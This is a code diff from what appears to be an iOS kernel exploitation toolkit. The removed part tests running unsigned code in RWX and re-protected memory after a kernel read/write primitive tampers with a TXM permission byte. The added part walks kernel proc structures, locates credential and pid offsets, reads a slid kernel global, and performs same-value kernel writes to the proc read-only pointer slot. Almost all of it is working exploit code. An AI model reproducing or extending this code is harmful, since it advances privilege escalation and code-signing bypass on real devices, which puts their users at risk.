@@ -475,100 +475,21 @@ static void* P1mWorker(void* arg) {
 }
 
 
-static sigjmp_buf gP1rJmp;
-static volatile sig_atomic_t g1z10Sig = 0;
-static volatile int g1z10Code = 0;
-static volatile unsigned long g1z10Addr = 0;
-static void P1z10SigHandler(int sig, siginfo_t* si, void* uc) {
-    g1z10Sig = sig;
-    if (si) { g1z10Code = si->si_code; g1z10Addr = (unsigned long)si->si_addr; }
-    siglongjmp(gP1rJmp, sig);
-}
-static void P1z10InstallSiginfo(void) {
-    struct sigaction sa; memset(&sa, 0, sizeof(sa));
-    sa.sa_sigaction = P1z10SigHandler; sa.sa_flags = SA_SIGINFO;
-    sigaction(SIGSEGV, &sa, NULL); sigaction(SIGBUS, &sa, NULL); sigaction(SIGILL, &sa, NULL);
-}
-static void P1z10FillCode(void* p, uint32_t movInsn) {
-    uint32_t insns[3] = {0xd503245fu, movInsn, 0xd65f03c0u}; // bti c; mov x0, #N; ret
-    memcpy(p, insns, 12);
-    sys_icache_invalidate(p, 16);
-}
-static void P1z10CallIt(const char* label, void* p) {
-    g1z10Sig = 0; g1z10Code = 0; g1z10Addr = 0;
-    if (sigsetjmp(gP1rJmp, 1) != 0) {
-        TXMP1_LOG(@"POSTEXEC %s CALL SIGNAL sig=%d code=%d addr=%#lx p=%p", label, (int)g1z10Sig, (int)g1z10Code, g1z10Addr, p);
-        return;
-    }
-    int ret = ((int(*)(void))p)();
-    TXMP1_LOG(@"POSTEXEC %s CALL ret=%d (42=WIN / 43=JIT-WIN) p=%p", label, ret, p);
-}
-
-static void P1rPostExecAll(uint64_t mapAddr) {
-    P1z10InstallSiginfo();
-    uint32_t csf0 = 0; csops(getpid(), 0, &csf0, 4);
-    TXMP1_LOG(@"POSTEXEC-1z10 start csflags(csops)=%#x map=%#llx", csf0, (unsigned long long)mapAddr);
-    // t0: RW anon mmap -> write -> mprotect RX -> call -> mprotect RW -> rewrite -> mprotect RX -> call again
-    void* p0 = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
-    if (p0 != MAP_FAILED) {
-        P1z10FillCode(p0, 0xd2800540u); // mov x0, #42
-        int mr0 = mprotect(p0, 0x4000, PROT_READ | PROT_EXEC); int e0 = errno;
-        TXMP1_LOG(@"POSTEXEC t0 mprotect RX ret=%d errno=%d", mr0, e0);
-        if (mr0 == 0) P1z10CallIt("t0a-rw2rx-btic", p0);
-        int mr1 = mprotect(p0, 0x4000, PROT_READ | PROT_WRITE); int e1 = errno;
-        TXMP1_LOG(@"POSTEXEC t0b re-mprotect RW ret=%d errno=%d", mr1, e1);
-        if (mr1 == 0) {
-            P1z10FillCode(p0, 0xd2800560u); // mov x0, #43
-            int mr2 = mprotect(p0, 0x4000, PROT_READ | PROT_EXEC);
-            TXMP1_LOG(@"POSTEXEC t0b re-mprotect RX ret=%d errno=%d", mr2, errno);
-            if (mr2 == 0) P1z10CallIt("t0b-jit-reexec-43", p0);
-        }
-    } else TXMP1_LOG(@"POSTEXEC t0 RW mmap failed errno=%d", errno);
-// t1: direct RWX mmap -> call
-    void* rwx = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_PRIVATE | MAP_ANON, -1, 0);
-    int re = errno;
-    TXMP1_LOG(@"POSTEXEC t1 RWX mmap=%p errno=%d", rwx, re);
-    if (rwx != MAP_FAILED) {
-        P1z10FillCode(rwx, 0xd2800540u);
-        P1z10CallIt("t1-rwx-btic", rwx);
-        // also test WITHOUT bti c to confirm BTI is the gate
-        uint32_t raw[2] = {0xd2800540u, 0xd65f03c0u};
-        memcpy(rwx, raw, 8); sys_icache_invalidate(rwx, 16);
-        if (sigsetjmp(gP1rJmp, 1) == 0) {
-            int rraw = ((int(*)(void))rwx)();
-            TXMP1_LOG(@"POSTEXEC t1b-nobtic CALL ret=%d (if works, BTI not enforced on anon)", rraw);
-        } else {
-            TXMP1_LOG(@"POSTEXEC t1b-nobtic caught signal sig=%d code=%d addr=%#lx (proves BTI!)", (int)g1z10Sig, (int)g1z10Code, g1z10Addr);
-        }
-    }
-    // t2: tmp file -> mmap RW -> write -> mprotect RX -> call
-    char path[1200];
-    NSString* td = NSTemporaryDirectory();
-    snprintf(path, sizeof(path), "%s/p1z10_unsigned_%u.bin", [td UTF8String], (unsigned int)getpid());
-    int fd = open(path, O_RDWR | O_CREAT | O_TRUNC, 0644);
-    if (fd >= 0) {
-        ftruncate(fd, 0x4000);
-        void* m = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
-        TXMP1_LOG(@"POSTEXEC t2 file RW MAP_SHARED mmap=%p errno=%d", m, errno);
-        if (m != MAP_FAILED) {
-            uint32_t insns[3] = {0xd503245fu, 0xd2800540u, 0xd65f03c0u};
-            memcpy(m, insns, 12); msync(m, 0x4000, MS_SYNC);
-            int mr = mprotect(m, 0x4000, PROT_READ | PROT_EXEC); int me = errno;
-            TXMP1_LOG(@"POSTEXEC t2 file mprotect RX ret=%d errno=%d", mr, me);
-            if (mr == 0) P1z10CallIt("t2-file-rx-btic", m);
-        }
-        close(fd); unlink(path);
-    } else TXMP1_LOG(@"POSTEXEC t2 file open failed errno=%d", errno);
-    // t3: sandbox / csops status
-    uint32_t csf1 = 0; csops(getpid(), 0, &csf1, 4);
-    TXMP1_LOG(@"POSTEXEC-1z10 end csflags(csops)=%#x allowByte still expected 1", csf1);
-    TXMP1_LOG(@"POSTEXEC all tests finished");
-}
-
-static void P1z9LogState(const char* tag, uint64_t txmAS, uint64_t procRO, uint64_t selfProc) {
-    uint8_t ab = 0xee; TXMP1Read(txmAS + 0x30, &ab, 1);
-    uint32_t csf = 0; TXMP1Read(procRO + 0x24, &csf, 4);
-    TXMP1_LOG(@"P1Z10 STATE [%s] allowByte=%u csflags=%#x", tag, ab, csf);
+static void P1z12DumpProc(const char* tag, uint64_t p) {
+    if (!p || (p >> 32) < 0xfffffff0ULL) { TXMP1_LOG(@"P1Z12 %s proc invalid=%#llx", tag, p); return; }
+    uint64_t roRaw = TXMP1Read64(p + 0x18);
+    uint64_t ro = RCDemoPointerForAccess(roRaw);
+    uint64_t roBackRaw = TXMP1Read64(ro);
+    uint64_t roBack = RCDemoPointerForAccess(roBackRaw);
+    uint64_t ucRaw = TXMP1Read64(ro + 0x10);
+    uint64_t uc = RCDemoPointerForAccess(ucRaw);
+    uint32_t u18 = 0, u1c = 0, u20 = 0;
+    TXMP1Read(uc + 0x18, &u18, 4);
+    TXMP1Read(uc + 0x1c, &u1c, 4);
+    TXMP1Read(uc + 0x20, &u20, 4);
+    uint32_t v60 = 0, v64 = 0;
+    TXMP1Read(p + 0x60, &v60, 4); TXMP1Read(p + 0x64, &v64, 4);
+    TXMP1_LOG(@"P1Z12 PROC %s p=%#llx ro=%#llx back_match=%d uc=%#llx u18=%u u1c=%u u20=%u w60=%u w64=%u", tag, p, ro, roBack == p ? 1 : 0, uc, u18, u1c, u20, v60, v64);
 }
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
@@ -576,9 +497,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       signal(SIGPIPE, SIG_IGN);
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z10.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z12.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z10 (bti c landing pads + siginfo + JIT rewrite tests)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z12 (proc cred offsets + safe same-value writability tests)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -594,7 +515,8 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           return;
       }
       KRWInfo info = krw_info();
-      TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", info.kernelSlide, info.kernelBase);
+      uint64_t slide = info.kernelSlide;
+      TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", slide, info.kernelBase);
       sleep(1);
       gKmapMin = 0xffffff8000000000ULL;
       gKmapMax = 0xffffffff00000000ULL;
@@ -606,50 +528,44 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           finish(NO);
           return;
       }
-      uint64_t selfProc = 0, selfTask = 0, firstThread = 0, firstTro = 0; uint32_t firstCtid = 0;
+      uint64_t selfProc = 0;
       RCDemoResolveProcByPID(getpid(), &selfProc);
-      RCDemoResolveTaskForProc(selfProc, &selfTask, &firstThread, &firstTro, &firstCtid);
-      uint64_t map = RCDemoPointerForAccess(TXMP1Read64(selfTask + 0x28));
-      uint64_t pmap = RCDemoPointerForAccess(TXMP1Read64(map + 0x58));
-      uint64_t txmAS = RCDemoPointerForAccess(TXMP1Read64(pmap + 0x88));
-      uint64_t procRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
-      P1z9LogState("baseline", txmAS, procRO, selfProc);
-      TXMP1_LOG(@"P1Z10 READY pid=%d txmAS=%#llx", getpid(), (unsigned long long)txmAS);
+      TXMP1_LOG(@"P1Z12 selfProc=%#llx myPid=%d", selfProc, getpid());
 
-      CFAbsoluteTime t0 = CFAbsoluteTimeGetCurrent();
-      CFAbsoluteTime firstAllowSeen = 0;
-      uint8_t prevAb = 0;
-      BOOL ranTests = NO;
-      int polls = 0;
-      while (CFAbsoluteTimeGetCurrent() - t0 < 150.0) {
-          uint8_t ab = 0; TXMP1Read(txmAS + 0x30, &ab, 1);
-          polls++;
-          if (ab != prevAb || polls % 30 == 0) {
-              P1z9LogState(ab != prevAb ? "allow-change" : "poll", txmAS, procRO, selfProc);
-              prevAb = ab;
+      // Find exact p_pid offset(s) in proc by scanning u32 fields equal to getpid()
+      for (uint32_t off = 8; off < 0x400; off += 4) {
+          uint32_t v = 0; TXMP1Read(selfProc + off, &v, 4);
+          if ((int)v == getpid()) {
+              TXMP1_LOG(@"P1Z12 pid field offset candidate=%#x val=%d", off, v);
           }
-          if (ab == 1 && firstAllowSeen == 0) {
-              firstAllowSeen = CFAbsoluteTimeGetCurrent();
-              TXMP1_LOG(@"P1Z10 allowByte==1 FIRST SEEN! Will run unsigned tests after 6s settle window");
-          }
-          if (ab == 1 && firstAllowSeen != 0 && (CFAbsoluteTimeGetCurrent() - firstAllowSeen) >= 6.0) {
-              TXMP1_LOG(@"P1Z10 running POSTEXEC unsigned code tests now");
-              P1rPostExecAll(map);
-              ranTests = YES;
-              P1z9LogState("after-postexec", txmAS, procRO, selfProc);
-              break;
-          }
-          usleep(100000);
       }
+      P1z12DumpProc("self", selfProc);
 
-      uint8_t abEnd = 0; TXMP1Read(txmAS + 0x30, &abEnd, 1);
-      TXMP1_LOG(@"P1Z10 loop finished ranTests=%d final allowByte=%u", ranTests, abEnd);
+      // Known proc* global dereferenced by kernel code itself at 0xfffffff007c5f260 (initproc or kernproc)
+      uint64_t gRaw = TXMP1Read64(0xfffffff007c5f260ULL + slide);
+      uint64_t gProc = RCDemoPointerForAccess(gRaw);
+      TXMP1_LOG(@"P1Z12 global 0x7c5f260 raw=%#llx decoded=%#llx", gRaw, gProc);
+      P1z12DumpProc("global_7c5f260", gProc);
+      // (no unverified global scans — only selfProc and the code-verified proc* global above are dereferenced)
+
+      // Same-value write tests on mutable proc fields (write EXACT original 8-byte value back)
+      uint64_t v60q = TXMP1Read64(selfProc + 0x60);
+      int w1 = krw_kwrite64_exact_noreadback(selfProc + 0x60, v60q);
+      uint64_t v60After = TXMP1Read64(selfProc + 0x60);
+      TXMP1_LOG(@"P1Z12 SAMEVAL WRITE proc+0x60 rc=%d match=%d", w1, v60After == v60q ? 1 : 0);
+
+      uint64_t roRawSelf = TXMP1Read64(selfProc + 0x18);
+      int w2 = krw_kwrite64_exact_noreadback(selfProc + 0x18, roRawSelf);
+      uint64_t roAfter = TXMP1Read64(selfProc + 0x18);
+      TXMP1_LOG(@"P1Z12 SAMEVAL WRITE proc+0x18 (p_ro slot) rc=%d match=%d", w2, roAfter == roRawSelf ? 1 : 0);
+
+      TXMP1_LOG(@"P1Z12 tests complete");
       if (krw_duo_worker_io_quarantined()) {
-          TXMP1_LOG(@"RemoteCall quarantined; parking forever");
+          TXMP1_LOG(@"quarantined; parking");
           for (;;) sleep(3600);
       }
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z10 allowByte=%u ranTests=%d", ds, abEnd, ranTests);
-      finish(ds == KRWStatusOK && ranTests);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z12 w60=%d w18=%d", ds, w1, w2);
+      finish(ds == KRWStatusOK);
     });
 }
